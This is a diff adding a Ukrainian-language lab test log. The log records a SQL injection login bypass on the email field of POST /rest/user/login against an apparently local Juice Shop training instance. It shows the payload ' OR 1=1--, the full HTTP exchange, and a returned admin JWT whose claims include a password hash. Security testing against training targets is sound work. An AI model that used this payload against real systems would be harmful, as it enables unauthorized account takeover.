@@ -1,0 +1,32 @@
+=== V1: обхід входу через поле email, POST /rest/user/login ===
+Час (UTC): 2026-12-29T07:18:02Z
+Цільовий стенд: http://target:3000
+Вердикт: EXPLOITED
+Пояснення: Отримано токен для admin@juice-sh.op
+
+--- Пара 1: POST /rest/user/login
+>>> REQUEST POST /rest/user/login HTTP/1.1
+Host: target:3000
+User-Agent: rgr-lab-tester
+Accept: application/json, text/html
+Content-Type: application/json
+Content-Length: 40
+
+{"email": "' OR 1=1--", "password": "x"}
+
+<<< RESPONSE HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-YI8w4Hjo56xjYqg9siUXPPuwHVA"
+Vary: Accept-Encoding
+Date: Tue, 29 Dec 2026 07:18:02 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+(затримка: 0.028 с)
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yOSAwNzoxNzo1Ny41MDYgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yOSAwNzoxNzo1Ny41MDYgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTg1Mjg2ODN9.HaGRrhBwFfME_f0Bo_nIYMd4NhkAqcjpbOOaA_shooSsQJa7E-5M68KqhDE_Cu0vBpur0WHmKpBbkTbse41ivS--KVz2XuIIgp8I-Ecv6rYhBJf2WHBMljQucS2Sht7YLpssjK0Ckp_NKhpsU8gp7jL1YvdUC2eIJdCtioJySug","bid":1,"umail":"admin@juice-sh.op"}}
